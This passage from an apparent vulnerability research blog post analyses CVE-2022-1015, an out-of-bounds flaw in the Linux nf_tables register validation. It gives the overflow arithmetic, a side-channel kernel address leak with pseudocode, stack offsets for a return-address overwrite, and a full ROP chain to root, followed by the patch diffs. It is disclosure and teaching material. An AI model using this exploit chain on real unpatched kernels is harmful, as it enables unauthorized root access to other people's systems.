+| **4** | `nft_immediate_expr` | `verdict=NF_DROP` | Since the rule is still evaluating, the conditions must match, and we drop the packet. |
+
+------------------------------------------------------------------------
+
+## 4. CVE-2022-1015
+
+After some hours of navigating the `nf_tables` API (`net/netfilter/nf_tables_api.c`) to get a feeling for how it works exactly, I decided to take a look at the precise validation logic of the registers that the user sends, and spotted some suspicious behavior. After contemplating whether I was losing it or not, I wrote a small PoC to trigger the vulnerability I found: an out-of-bounds (OOB) read and write primitive on the stack.
+
+After finding a contrived way to leak a kernel address, gaining control of the instruction pointer was relatively easy. A bit of creative ROP later, and the root shell is a fact.
+
+### 4.1. Root cause
+
+Whenever the `init` routine of an expression needs to parse a register from the user’s netlink message, the `nft_parse_register_load` or `nft_parse_register_store` routine is called depending on if this is a source register or a destination register. I added some comments:
+
+``` c
+int nft_parse_register_load(const struct nlattr *attr, u8 *sreg, u32 len)
+{
+    
+    /* Given a netlink attribute and the length
+     * that is required to read the requested data,
+     * write a register index to `sreg` or return
+     * an error on failure. */
+    
+    u32 reg;
+    int err;
+    
+    
+    reg = nft_parse_register(attr);
+    err = nft_validate_register_load(reg, len);
+    if (err < 0)
+        return err;
+    
+    /* Write resulting index to the nft_expr.data structure. */
+    *sreg = reg;
+    return 0;
+}
+
+-----
+    
+static unsigned int nft_parse_register(const struct nlattr *attr)
+{
+    /* Convert a register to an index in nft_regs */
+    
+    unsigned int reg;
+    
+    /* Get specified register from netlink attribute */
+    reg = ntohl(nla_get_be32(attr));
+    
+    switch (reg) {
+    /* If it's 0 to 4 inclusive, 
+     * it's an OG 16-byte register and we need to 
+     * multiply the index by 4 (4*4=16) */
+    case NFT_REG_VERDICT...NFT_REG_4:
+        return reg * NFT_REG_SIZE / NFT_REG32_SIZE;
+            
+    /* Else we subtract 4, since we need to account
+     * for the OG registers above. */
+    default:
+        return reg + NFT_REG_SIZE / NFT_REG32_SIZE - NFT_REG32_00;
+    }
+
+    /* So supplied values of 1, 2, 3, 4 map to 
+     * OG 16-byte registers, with indices 4, 8,
+     * 12, 16
+     * Supplied values of 5, 6, 7 overlap the verdict,
+     * 8,9,10,11   overlap with OG register 1
+     * 12,13,14,15 overlap with OG register 2
+     * etc. */
+
+}
+
+-----
+
+static int nft_validate_register_load(enum nft_registers reg, unsigned int len)
+{
+    /* We can never read from the verdict register,
+     * so bail out if the index is 0,1,2,3 */
+    if (reg < NFT_REG_1 * NFT_REG_SIZE / NFT_REG32_SIZE)
+        return -EINVAL;
+	
+    /* Invalid operation, bail out */
+    if (len == 0)
+        return -EINVAL;
+	
+    /* If there would be an OOB access whenever
+     * `reg` is taken as index and `len` bytes are read,
+     * bail out. 
+     * sizeof_field(struct nft_regs, data) == 0x50 */
+    if (reg * NFT_REG32_SIZE + len > sizeof_field(struct nft_regs, data)) 
+        return -ERANGE;
+
+    return 0;
+}    
+```
+
+The `*_store` variants are virtually identical, except that they permit writing to the verdict under some conditions.
+
+After zooming in on the very last validation check, something clearly seems off here:
+
+``` c
+if (reg * NFT_REG32_SIZE + len > sizeof_field(struct nft_regs, data))
+```
+
+This just smells of an integer overflow, doesn’t it? If we can get `reg` to contain some value that when multiplied by 4 would overflow when `len` is added, we satisfy the condition. In `nft_parse_register_load`, the least significant byte of the `reg` is still written to the `u8 *sreg` pointer, landing up in our `nft_expr` and used as an index later.
+
+``` c
+*sreg = reg;
+```
+
+But, can we? `reg` is an `enum nft_registers` in the validation routine, anyway. We can pass values ranging from `0x00000001` to `0xfffffffb` inclusive, the range of `nft_parse_register`, but will `reg` actually turn out to be a 32-bit value in `nft_validate_register_load`? It’s well-known that compilers might shrink enum types if a smaller type can represent all the values. Let’s get a second opinion.
+
+From the [GCC manual](https://gcc.gnu.org/onlinedocs/gcc-8.2.0/gcc/Structures-unions-enumerations-and-bit-fields-implementation.html#Structures-unions-enumerations-and-bit-fields-implementation):
+
+``` plaintext
+The integer type compatible with each enumerated type (C90 6.5.2.2, C99 and C11 6.7.2.2).
+Normally, the type is unsigned int if there are no negative values 
+in the enumeration, otherwise int. If -fshort-enums is specified,
+then if there are negative values it is the first 
+of signed char, short and int that can represent all the values, 
+otherwise it is the first of unsigned char, unsigned short and unsigned int 
+that can represent all the values.
+
+On some targets, -fshort-enums is the default; this is determined by the ABI.
+```
+
+So TL;DR: maybe? It depends on the ABI and potentially the optimization level. I wasn’t able to find any conclusive evidence whether this option is enabled or not for a default Linux build.
+
+The generated assembly doesn’t lie though. Time to take a look:
+
+```
+0000000000001b60 <nft_parse_register_load>:
+    1b60:	e8 00 00 00 00       	call   1b65 <nft_parse_register_load+0x5>
+    1b65:	55                   	push   rbp
+    1b66:	8b 47 04             	mov    eax,DWORD PTR [rdi+0x4]
+    1b69:	0f c8                	bswap  eax
+    1b6b:	89 c7                	mov    edi,eax
+    1b6d:	8d 48 fc             	lea    ecx,[rax-0x4]
+    1b70:	c1 e7 04             	shl    edi,0x4
+    1b73:	48 89 e5             	mov    rbp,rsp
+    1b76:	c1 ef 02             	shr    edi,0x2
+    1b79:	83 f8 04             	cmp    eax,0x4
+    1b7c:	89 f8                	mov    eax,edi
+    1b7e:	0f 47 c1             	cmova  eax,ecx
+    1b81:	85 d2                	test   edx,edx
+    1b83:	74 13                	je     1b98 <nft_parse_register_load+0x38>
+    1b85:	83 f8 03             	cmp    eax,0x3
+    1b88:	76 0e                	jbe    1b98 <nft_parse_register_load+0x38>
+    1b8a:	8d 14 82             	lea    edx,[rdx+rax*4]
+    1b8d:	83 fa 50             	cmp    edx,0x50
+    1b90:	77 0d                	ja     1b9f <nft_parse_register_load+0x3f>
+    1b92:	88 06                	mov    BYTE PTR [rsi],al
+    1b94:	5d                   	pop    rbp
+    1b95:	31 c0                	xor    eax,eax
+    1b97:	c3                   	ret    
+    1b98:	b8 ea ff ff ff       	mov    eax,0xffffffea
+    1b9d:	5d                   	pop    rbp
+    1b9e:	c3                   	ret    
+    1b9f:	b8 de ff ff ff       	mov    eax,0xffffffde
+    1ba4:	5d                   	pop    rbp
+    1ba5:	c3                   	ret    
+```
+
+The function calls were inlined quite well. The relevant computation is at `1b8a`:
+
+``` nasm
+lea    edx, [rdx+rax*4]
+cmp    edx, 0x50
+ja     1b9f <nft_parse_register_load+0x3f>
+mov    BYTE PTR [rsi], al
+```
+
+`rax` is the result of `nft_parse_register`, `rdx` is the supplied `len`, and `rsi` is the `sreg` pointer. We’re in the clear for now!
+
+`nft_parse_register_store` exhibits the same behavior. As the registers live on the stack, our out of bounds vulnerability will of course be relative to the stack. This is good, because with some luck, we can just overwrite a return address directly.
+
+To give an example of vulnerable input, a register of `0xfffffffb` and a length of `0x20` would evaluate to `0xfffffffb * 4 + 0x20 = 0x0c < 0x50`. After validation `(u8)0xfffffffb = 0xfb` would be written to `*sreg`.
+
+One problem though: are there any expressions that will actually let us use a length that can overflow upon addition? After some investigation, I found that `nft_bitwise` and `nft_payload` both allow you to pass your own length, from `0x00` to `0xff`. Most other expressions seem to use static lengths that are too small.
+
+Seems promising so far. The next step is to take these exploit primitives under the loop a bit more.
+
+------------------------------------------------------------------------
+
+### 4.2. Examining the exploit primitives
+
+If we can clearly define what kind of power these primitives gain us, exploiting the vulnerability should be a lot easier. Bear with me, we’re going to have to do some pretty annoying arithmetic.
+
+There’s three *overflow points* that we can use for the register multiplication, since it is multiplied by `4 = 2^2`: `2^32 - 1`, `2^31 - 1` and `2^30 - 1` (respectively `0xffffffff`, `0x7fffffff`, and `0x3fffffff`). These values can be decremented until adding our maximum allowed length after it is multiplied by four does not result in an overflow anymore. One extra caveat is that we can’t use values greater than `0xfffffffb`, as mentioned before.
+
+Given a specific length, the least significant bytes of all values that are overflowable using this length form our interval of OOB indices we can use.
+
+It turns out that it doesn’t really matter which overflow point is used. Take for example eligible values with an LSB of `0xf0`:
+
+``` plaintext
+0xfffffff0 * 4 = 0xffffffc0
+0x7ffffff0 * 4 = 0xffffffc0
+0x3ffffff0 * 4 = 0xffffffc0
+```
+
+From now on, we’ll just use register values in the vicinity of `0x7fffffff`.
+
+We previously landed on `nft_payload` and `nft_bitwise`. Some properties of these expressions:
+
+- `nft_payload` can only perform an OOB write, whilst `nft_bitwise` can perform an OOB write and an OOB read.
+- `nft_payload` can OOB write up to 0xff bytes of arbitrary data.
+- `nft_bitwise` can realistically only write up to 0x40 bytes of arbitrary data and read up to 0x40 bytes of stack data to the register space.
+  - `nft_bitwise` requires an `sreg` and a `dreg`, both which need to pass the validation with the same length value.
+  - We only have `0x40` bytes of real register space, so if we want to either read to or write from the registers space, we cannot pass the validation with a length greater than `0x40`.
+
+We can use a larger length for `nft_bitwise`, but that would mean that both the `sreg` and the `dreg` need to be out of bounds, which is not very useful for our purposes. Therefore, we will work with the length constraint of `0x40` for now.
+
+Keeping this information in mind, what kind of exploitation primitive bounds can we come up with?
+
+`nft_bitwise` has a maximum length of `0x40`. This means that the register value multiplied by four should be *at least* `0xffffffc0`. The highest value we can get by multiplying by four is `0xfffffffb`, and since `0xfffffffb + 0x40 = 0x3b <= 0x50` this will pass validation.
+
+`0x7ffffff0 * 4 = 0xffffffc0`: lower bound is `0xf0`.  
+`0x7fffffff * 4 = 0xfffffffb`: upper bound is `0xff`.
+
+Translating this into byte offsets from the `struct nft_regs`:
+
+``` plaintext
+0xf0 * 4 =        0x3c0  
+0xff * 4 + 0x40 = 0x43c
+```
+
+`nft_bitwise` can read and write OOB through offsets `[0x3c0, 0x43c]` from the `struct nft_regs`.
+
+`nft_payload` has a maximum length of `0xff`. This means that the register value multipled by four should be *at least* `0xffffff01`. It should also be *at most* `0xffffffaf`, since `0xffffffaf + 0xff = 0x50 <= 0x50`. You can of course just use a length smaller than `0xff`, but since every decrement of the initial register value will both “gain” you 4 bytes (because the multiplication results in four less) and “lose” you 4 bytes (because the OOB index is decremented by one) this doesn’t further bound the interval.
+
+`0x7fffffc1 * 4 = 0xffffff04`: lower bound is `0xc1`.  
+`0x7fffffeb * 4 = 0xffffffac`: upper bound is `0xeb`.
+
+Translating into byte offsets:
+
+``` plaintext
+0xc1 * 4        = 0x304
+0xeb * 4 + 0xff = 0x4ab
+```
+
+`nft_payload` can write OOB through offsets `[0x304, 0x4ab]` from the `struct nft_regs`.
+
+Now that that’s settled, what is actually on the stack at these offsets?
+
+The `nft_do_chain` routine can be called through a lot of different code paths. There’s a few factors that will change the stack layout before the `nft_do_chain` stack frame:
+
+- Whether the chain hook is set to `input` or `output`.
+  - If we have an `input` chain hook, the hook will be triggered in the respective network device’s softirq context with the softirq stack.
+  - If we have an `output` chain hook, the hook will be triggered in `send*` syscall context with the syscall stack.
+- The protocol that we are using
+  - Sending a raw IP packet will have a drastically different call stack than sending e.g. an UDP packet.
+
+I suspect you can get quite a variety of different call stacks by tinkering around with different combinations of protocols, interfaces, and hook locations. For now, we’ll be using an `output` chain with a UDP packet.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/stack_layout_output_udp.png)
+
+*Stack layout and out of bounds reaches in nft_do_chain when a sent UDP packet reaches the output hook*
+
+------------------------------------------------------------------------
+
+### 4.3. Side-channel information leak
+
+In order to create a stable exploit we will have to leak a kernel image address first.
+
+The kernel image base address has 9 bits of entropy, meaning there are 512 different positions the kernel can be loaded at. Depending on your attack scenario, a 1 in 512 probability of suceeding is perfectly fine, but it’d be nice if we can get a stable exploit out of this.
+
+The most straightforward step is to try to use our `nft_bitwise` OOB read primitive to write some stack data back to our registers. Since the total interval we can read is `0x7c` bytes long, there’s a very decent chance a kernel address is in there.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/nft_bitwise_oob_reach.png)
+
+*nft_bitwise OOB reach*
+
+It’s our lucky day! There’s two:
+
+``` plaintext
+gef➤  x/bx 0xffffffff815b49c1
+0xffffffff815b49c1 <import_iovec+49>:	0xc9
+gef➤  x/bx 0xffffffff819ac3ec
+0xffffffff819ac3ec <copy_msghdr_from_user+92>:	0xba
+```
+
+Writing these to the registers is one thing, but actually extracting them is another. After investigating, it seemed like there is no easy way to read out registers directly whenever `nft_do_chain` is executing.
+
+In my original report to security@k.o, I was made aware of the `nft_dynset` expression by a netfilter maintainer, which has support for *dynamic sets* that can act as some kind of database that can be written to and read from across different `nft_do_chain` runs. Apparently, the `nft_payload` also supported writes to the packet itself, which I totally missed.
+
+Instead, I went with a side-channel attack. Due to the very nature of `nf_tables`, you can cause side effects. In fact, you could argue it’s not even side effects, rather just primary effects.
+
+By creating rules that either drop or accept the packet based on the value of the kernel address that we’re copying over, we can slowly deduce what the value is by examining whether packets we send are also received. Something along the lines of:
+
+1.  Create a UDP socket that receives packets on `127.0.0.1:9999`:
+    - It should receive these packets in a different thread.
+    - A message should be sent back for every packet it receives.
+2.  Add a rule that:
+    1.  Copies over a kernel address to the registers with `nft_bitwise`.
+    2.  Uses `nft_cmp_expr` to compare the address to some constant.
+    3.  Drop packet if the comparison evaluated to true.
+3.  Send an UDP packet to `127.0.0.1:9999`
+    - We can determine some information about the kernel address based on whether we get a message back.
+4.  Repeat 2 and 3 with adequate values until you have enough information to determine the address itself.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/please_learn_me_how_to_make_graphics.png)
+
+There’s still some caveats. For example, the packet that is sent back might also be inadvertedly dropped. To mitigate this, we can add some noise reduction, for which we’ll need a base chain and an auxiliary regular chain.
+
+Rule in base chain:
+
+| **#** | **Expression** | **Arguments** | **Comment** |
+|----|----|----|----|
+| **0** | `nft_payload` | `base=NFT_PAYLOAD_TRANSPORT_HEADER` `offset=offsetof(udphdr, dport)` `len=sizeof_field(udphdr, dport)` | Write the packet destination port to register 8. |
+| **1** | `nft_cmp_expr` | `op=NFT_CMP_EQ` `sreg=8` `data=9999` | Equate the destination port to `9999`, issue`NFT_BREAK` if this results in a mismatch. |
+| **2** | `nft_payload` | `base=NFT_PAYLOAD_INNER_HEADER` `offset=0` `len=8` | Write first eight inner packet bytes to register 8. |
+| **3** | `nft_cmp_expr` | `op=NFT_CMP_EQ` `sreg=8` `data=0xdeadbeef0badc0de` | Compare first eight packet bytes to magic value, issue `NFT_BREAK` if this results in a mismatch. |
+| **4** | `nft_immediate_expr` | `verdict=NFT_JUMP` `chain=aux_chain` | Since the rule is still evaluating, the conditions must match, and we call our auxiliary chain. |
+
+Rule in auxiliary chain:
+
+| **#** | **Expression** | **Arguments** | **Comment** |
+|----|----|----|----|
+| **0** | `nft_bitwise` | `op=NFT_BITWISE_RSHIFT` `data=SHIFT_AMT` `dreg=OOB_OFFSET` `sreg=8` | Write kernel address to registers using OOB read, shifting by `SHIFT_AMT` bits to get the desired address byte to the right register. |
+| **1** | `nft_cmp` | `op=NFT_CMP_GT` `sreg=ADDRESS_OFFSET` `data=COMPARAND` | Compare kernel address byte to `COMPARAND`, issue `NFT_BREAK` if this results in a mismatch. |
+| **2** | `nft_immediate` | `verdict=NFT_DROP` | Drop packet if address byte is greater than `COMPARAND`. |
+
+By checking the destination port and comparing the first eight bytes of the inner header to a magic value, we can selectively trigger the side effect for packets we want.
+
+By dynamically changing `COMPARAND` we can binary search for a kernel address byte in `O(log(n))` time. By dynamically changing `SHIFT_AMT` to the next multiple of eight we can move on to the next address byte and start over again.
+
+------------------------------------------------------------------------
+
+#### 4.3.1. Leak pseudocode
+
+Some python pseudocode for performing the address leak. Funnily enough, I could’ve easily actually implemented this in python. Goes to show that you don’t always need to write your kernel exploits in C :p
+
+``` python
+# We assume a secondary thread is receiving UDP packets on 127.0.0.1:9999
+# and all the necessary nf_tables stuff has already been set up,
+# e.g. table, base and auxiliary chain.
+
+def leak_byte(pos):
+    s = socket.socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP)
+    s.settimeout(200) # 200ms should be more than enough
+    s.bind(("127.0.0.1", 1234))
+    
+    # search bounds
+    low = 0, high = 255
+    
+    while True:
+        mid = (low + high) // 2
+        
+        # if our search found the value, return it
+        if low == high:
+            s.close()
+            return mid
+        
+        set_leak_rule(SHIFT_AMT=pos*8, COMPARAND=mid)
+        
+        # Send packet and trigger the auxiliary chain
+        s.sendto(pack(0xdeadbeef0badc0de), ("127.0.0.1", 9999))
+        
+        # Secondary thread sends back to 127.0.0.1:1234
+        res = s.recvfrom(0x2000)
+        
+        if not res:
+            # our packet got dropped, because nothing got sent back in 200ms
+            # which means that byte to leak >= mid
+            low = mid
+        else:
+            # sanity check
+            if res != b"MSG_OK":
+                print("Something went wrong")
+                return None
+            
+            # Our packet got accepted, which means that
+            # byte to leak < mid
+            high = mid - 1
+
+leak_bytes = lambda: [leak_byte(i*8) for i in range(4)]
+```
+
+------------------------------------------------------------------------
+
+### 4.4. Arbitrary code execution
+
+Now that we have the leak, arbitrary code execution is quite easy. The `nft_payload` OOB write primitive should be able to easily write a ROP chain to the stack somewhere, right??
+
+Nope. We’re very unlucky, at least on this particular kernel. The `nft_payload` OOB write almost entirely aligns with the `udp_sendmsg` routine its stack frame. The `udp_sendmsg` return address is located at offset `+0x2f8` relative to the registers, which is too low to reach with `nft_payload` or `nft_bitwise` (we can write starting from offset `+0x304`, so close…). The `inet_sendmsg` return address is located at offset `+0x4a8`. We can technically reach this (and overwrite its lower three bytes), but there’s a stack canary at `+0x0458` that we would need to overwrite as well in order to achieve this. This would of course crash the kernel, so it’s not an option.
+
+I successfully managed to use this method on another kernel build, but it seems like it’s going to be a bit harder on the one i’m using for this blog post. The discrepancy most likely has to do with inlining optimizations.
+
+Now, we could maybe some contrived stack frame hacking to overwrite local variables in `udp_sendmsg`. We could also try overwriting the verdict chain pointer, using a register value of e.g. `0x7fffff00` (I think this could be a really cool technique; consider it a challenge!).
+
+Let’s just try changing the base chain hook first though. We were using an `output` chain, what happens if we change it to an `input` one?
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/stack_layout_input_udp.png)
+
+*Stack layout and out of bounds reaches in nft_do_chain whenever a sent UDP packet reaches the input hook*
+
+That looks a lot better! We can overwrite the return address of the `__netif_receive_skb_one_core` frame (offset `+0x328`), which returns to `__netif_receive_skb`. Because it is still relatively close to the top of our `nft_payload` OOB reach area, we can make our OOB index point to this return address directly, bypassing the stack canary at offset `+0x310`. Offset `+0x328` translates to index `0xca`.
+
+To trigger the return address overwrite, we create a new `input` chain in the table, and add a rule to it with an `nft_payload` that writes `0xff` bytes from the inner header of the packet to index `0xca`. Then we send a packet with the payload, and boom.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/rip_control_thankgod.png)
+
+🥳🥳🥳🥳🥳
+
+Phew, I was a bit worried that I’d have to come up with another exploitation strategy to finish this post.
+
+Our ROP chain can be `0x1a7-0x24=0x183` bytes long; that’s 48 gadgets, which should be more than enough to elevate a target process (internally represented as a `struct task_struct`) to root privileges.
+
+In theory, we only need to set the target credentials to the initial (root) credentials to achieve this. We still need to worry about switching to root namespaces, but I *think* you can do this from usermode as well if you have root credentials. `switch_task_namespaces` can be used to make sure.
+
+In practice, we also need to gracefully return from the mess we made. We’ve switched to the `input` chain, which means that our ROP chain is actually running in a softirq context. We will need to figure out how to leave this context and cleanly return to userspace, as you cannot do it from here without bricking the kernel.
+
+Because we’re in a softirq context, we can’t just call routines like `bpf_get_current_task()` to get a reference to the current `struct task_struct`. A softirq can be rescheduled to a different CPU whenever, and there’s no guarantee that our process is even running on any CPU at the moment. Shortly said: there is no concept of a “current task” in a softirq, and it’s probably a bad idea to try to access the percpu current task inside of one. When I tried doing this, chaos ensued. You can still elevate your task by resolving the `struct task_struct*` with e.g. `find_task_by_pid_ns`, but it is probably a better idea to just force leave the softirq context. Most of these routines are not made for running in a softirq, and i’d rather not have to deal with random deadlocks and such. Besides, we’re already destroying the stack beyond repair, so we’re going to have to do this anyway.
+
+------------------------------------------------------------------------
+
+#### 4.4.1. Leaving the softirq context
+
+Okay, so for reference, we are currently in the `NET_RX_SOFTIRQ` softirq, which is triggered for a specific (virtual) network interface whenever a packet is delivered to it. You can take a look at the call stack again above.
+
+Force leaving the softirq is not without consequences and we might accidentally corrupt some stuff (e.g. some locks might deadlock). However, it’s probably going to be fine because we can discard this network interface immediately when we change to the root network namespace.
+
+To figure out how to return to the syscall context, let’s take a closer look at the `do_softirq` routine, where `__do_softirq` is called, which is where `net_rx_action` is ultimately dispatched:
+
+``` c
+/*
+ * Macro to invoke __do_softirq on the irq stack. This is only called from
+ * task context when bottom halves are about to be reenabled and soft
+ * interrupts are pending to be processed. The interrupt stack cannot be in
+ * use here.
+ */
+#define do_softirq_own_stack()						\
+{									\
+	__this_cpu_write(hardirq_stack_inuse, true);			\
+	call_on_irqstack(__do_softirq, ASM_CALL_ARG0);			\
+	__this_cpu_write(hardirq_stack_inuse, false);			\
+}
+
+---
+
+asmlinkage __visible void do_softirq(void)
+{
+    __u32 pending;
+    unsigned long flags;
+
+    if (in_interrupt())
+	    return;
+
+    local_irq_save(flags);
+
+    pending = local_softirq_pending();
+
+    if (pending && !ksoftirqd_running(pending))
+        do_softirq_own_stack();
+
+    local_irq_restore(flags);
+}
+```
+
+``` c
+asmlinkage __visible void __softirq_entry __do_softirq(void)
+{
+    
+    unsigned long end = jiffies + MAX_SOFTIRQ_TIME;
+    unsigned long old_flags = current->flags;
+    int max_restart = MAX_SOFTIRQ_RESTART;
+    struct softirq_action *h;
+    bool in_hardirq;
+    __u32 pending;
+    int softirq_bit;
+
+    /*
+     * Mask out PF_MEMALLOC as the current task context is borrowed for the
+     * softirq. A softirq handled, such as network RX, might set PF_MEMALLOC
+     * again if the socket is related to swapping.
+     */
+    current->flags &= ~PF_MEMALLOC;
+    pending = local_softirq_pending();
+
+    softirq_handle_begin();
+    in_hardirq = lockdep_softirq_start();
+	
+    account_softirq_enter(current);
+
+    restart:
+    /* Reset the pending bitmask before enabling irqs */
+    set_softirq_pending(0);
+    
+    local_irq_enable();
+
+    h = softirq_vec;
+
+    while ((softirq_bit = ffs(pending))) {
+        unsigned int vec_nr;
+        int prev_count;
+
+        h += softirq_bit - 1;
+
+        vec_nr = h - softirq_vec;
+        prev_count = preempt_count();
+
+        kstat_incr_softirqs_this_cpu(vec_nr);
+
+        trace_softirq_entry(vec_nr);
+        h->action(h); // <---------- net_rx_action is called here
+        trace_softirq_exit(vec_nr);
+        if (unlikely(prev_count != preempt_count())) {
+            pr_err("huh, entered softirq %u %s %p with preempt_count %08x, exited with %08x?\n",
+                    vec_nr, softirq_to_name[vec_nr], h->action,
+                    prev_count, preempt_count());
+            preempt_count_set(prev_count);
+        }
+        h++;
+        pending >>= softirq_bit;
+    }
+
+    if (!IS_ENABLED(CONFIG_PREEMPT_RT) &&
+        __this_cpu_read(ksoftirqd) == current)
+        rcu_softirq_qs();
+
+    local_irq_disable();
+
+    pending = local_softirq_pending();
+    if (pending) {
+        if (time_before(jiffies, end) && !need_resched() &&
+            --max_restart)
+            goto restart;
+
+        wakeup_softirqd();
+    }
+
+    account_softirq_exit(current);
+    lockdep_softirq_end(in_hardirq);
+    softirq_handle_end();
+    current_restore_flags(old_flags, PF_MEMALLOC);
+}
+```
+
+A bit of a complex mechanism, but the main takeaways are that after pending softirqs have been processed, irqs are disabled on this CPU with `local_irq_disable()`. Then `softirq_handle_end()` adjusts the preempt count (see [this LWN article](https://lwn.net/Articles/831678/)) and then the old syscall stack is restored in `do_softirq` (in the `do_softirq_own_stack` macro). Finally, irqs are enabled again. This is needed for syscall contexts to behave correctly, at least eventually.
+
+Due to inlining there’s actually no other ROP gadget that performs `softirq_handle_end`, so we’ll need to return to `__do_softirq` to call it. We can use a separate `cli; ret` gadget to perform `local_irq_disable()` first, and skip over the whole `wakeup_softirqd` business.
+
+I think there’s chance that we’re preventing some softirqs from ever running by doing this. This doesn’t seem to matter for the exploit, but maybe it can break other stuff. To fix this, you could return to the original return address and fake a stack frame before continuing.
+
+```
+Dump of assembler code for function __do_softirq:
+...
+...
+    0xffffffff8200019d <+413>:	call   0xffffffff810a8dc0 <wakeup_softirqd>
+    0xffffffff820001a2 <+418>:	add    DWORD PTR gs:[rip+0x7e01f9d3],0xffffff00        # 0x1fb80 <__preempt_count>
+    0xffffffff820001ad <+429>:	mov    eax,DWORD PTR gs:[rip+0x7e01f9cc]        # 0x1fb80 <__preempt_count>
+    0xffffffff820001b4 <+436>:	test   eax,0xffff00
+    0xffffffff820001b9 <+441>:	jne    0xffffffff8200028e <__do_softirq+654>
+    0xffffffff820001bf <+447>:	mov    edx,DWORD PTR [rbp-0x58]
+    0xffffffff820001c2 <+450>:	mov    rax,QWORD PTR gs:0x1fbc0
+    0xffffffff820001cb <+459>:	and    edx,0x800
+    0xffffffff820001d1 <+465>:	and    DWORD PTR [rax+0x2c],0xfffff7ff
+    0xffffffff820001d8 <+472>:	or     DWORD PTR [rax+0x2c],edx
+    0xffffffff820001db <+475>:	add    rsp,0x30
+    0xffffffff820001df <+479>:	pop    rbx
+    0xffffffff820001e0 <+480>:	pop    r12
+    0xffffffff820001e2 <+482>:	pop    r13
+    0xffffffff820001e4 <+484>:	pop    r14
+    0xffffffff820001e6 <+486>:	pop    r15
+    0xffffffff820001e8 <+488>:	pop    rbp
+    0xffffffff820001e9 <+489>:	ret    
+```
+
+So after disabling interrupts, we jump to `__do_softirq` after making sure that `rbp-0x58` points to the old process flags (`0x400100`), and then we can continue from a syscall context.
+
+------------------------------------------------------------------------
+
+#### 4.4.2. Elevating privileges and returning to usermode
+
+Now that we’re back in normal syscall context, we can safely call everything we want. Our rop chain is going to
+
+1.  call `switch_task_namespaces(current, &init_nsproxy)`
+2.  call `commit_creds(&init_cred)`
+3.  return to usermode
+
+Easy enough right? The `bpf_get_current_task` routine will return the current task, and you just need some light gadget glue to chain it all together.
+
+To return to usermode, it’s the easiest to use `do_softirq`’s epilogue to pop the old stack pointer into rsp, then return control to the syscall stack. This can be done with e.g. an `add rsp, <offset>; ret` gadget. As an added benefit, we don’t risk leaving the syscall call stack state broken.
+
+Initially I tried to just return to `syscall_return_via_sysret` directly with appropriate `rcx` and `r11` values, but somehow you hit a guard page then.
+
+To reiterate, we are first running the `__do_softirq` epilogue, then our privilege escalation code, and then the `do_softirq` epilogue, essentially just squeezing our payload inbetween these two.
+
+Final ROP chain:
+
+``` c
+int i = 0;
+#define _rop(x) do { if ((i+1)*8 > rop_length) { puts("ROP TOO LONG"); exit(EXIT_FAILURE);} rop[i++] = (x); } while (0)
+
+// clear interrupts
+_rop(kernel_base + CLI_OFF);
+    
+// make rbp-0x58 point to 0x40010000
+// this is just a random place in .text
+_rop(kernel_base + POP_RBP_OFF);
+_rop(kernel_base + OLD_TASK_FLAGS_OFF + 0x58);
+    
+/* Cleanly exit softirq and return to syscall context */
+_rop(kernel_base + __DO_SOFTIRQ_OFF + 418);
+    
+// stack frame was 0x60 bytes
+for(int j = 0; j < 12; ++j) _rop(0);
+
+/* We're already on 128 bytes here */
+
+// switch_task_namespaces(current, &init_nsproxy)
+_rop(kernel_base + BPF_GET_CURRENT_TASK_OFF);
+_rop(kernel_base + MOV_RDI_RAX_OFF);
+_rop(kernel_base + POP_RSI_OFF);
+_rop(kernel_base + INIT_NSPROXY_OFF);
+_rop(kernel_base + SWITCH_TASK_NAMESPACES_OFF);
+
+// commit_cred(&init_cred)
+_rop(kernel_base + POP_RDI_OFF);
+_rop(kernel_base + INIT_CRED_OFF);
+_rop(kernel_base + COMMIT_CREDS_OFF);
+
+// pass control to system call stack
+// this is offset +0xc0 from our rop chain
+// target is at   +0x168
+_rop(kernel_base + 0x28b2e4); // add rsp, 0x90; pop rbx; pop rbp; ret
+```
+
+------------------------------------------------------------------------
+
+### 4.5. Demo
+
+*Video:* [asciicast](https://asciinema.org/a/zIlTY7p1JRf0y4I8zbGLkpg6H)
+
+------------------------------------------------------------------------
+
+### 4.6. Affected versions and patch
+
+Kernels starting from version 5.12 are vulnerable ([commit 345023b0db31](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=345023b0db315648ccc3c1a36aee88304a8b4d91)), and the vulnerability was patched in version 5.17 ([commit 6e1acfa387b9](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=6e1acfa387b9ff82cfc7db8cc3b6959221a95851)).
+
+``` diff
+diff --git a/net/bridge/netfilter/nft_meta_bridge.c b/net/bridge/netfilter/nft_meta_bridge.c
+index 8e8ffac037cd4..97805ec424c19 100644
+--- a/net/bridge/netfilter/nft_meta_bridge.c
++++ b/net/bridge/netfilter/nft_meta_bridge.c
+@@ -87,9 +87,8 @@ static int nft_meta_bridge_get_init(const struct nft_ctx *ctx,
+ 		return nft_meta_get_init(ctx, expr, tb);
+ 	}
+ 
+-	priv->dreg = nft_parse_register(tb[NFTA_META_DREG]);
+-	return nft_validate_register_store(ctx, priv->dreg, NULL,
+-					   NFT_DATA_VALUE, len);
++	return nft_parse_register_store(ctx, tb[NFTA_META_DREG], &priv->dreg,
++					NULL, NFT_DATA_VALUE, len);
+ }
+```
+
+This change introduced the vulnerability. Before, the return value of `nft_parse_register` was implicitly downcasted to an u8 by assignment to `priv->dreg`.
+
+The vulnerability was patched by strictly validating the input registers before they are used. IMO, this is the correct way to do it.
+
+``` diff
+diff --git a/net/netfilter/nf_tables_api.c b/net/netfilter/nf_tables_api.c
+index d71a33ae39b35..1f5a0eece0d14 100644
+--- a/net/netfilter/nf_tables_api.c
++++ b/net/netfilter/nf_tables_api.c
+@@ -9275,17 +9275,23 @@ int nft_parse_u32_check(const struct nlattr *attr, int max, u32 *dest)
+ }
+ EXPORT_SYMBOL_GPL(nft_parse_u32_check);
+ 
+-static unsigned int nft_parse_register(const struct nlattr *attr)
++static unsigned int nft_parse_register(const struct nlattr *attr, u32 *preg)
+ {
+ 	unsigned int reg;
+ 
+ 	reg = ntohl(nla_get_be32(attr));
+ 	switch (reg) {
+ 	case NFT_REG_VERDICT...NFT_REG_4:
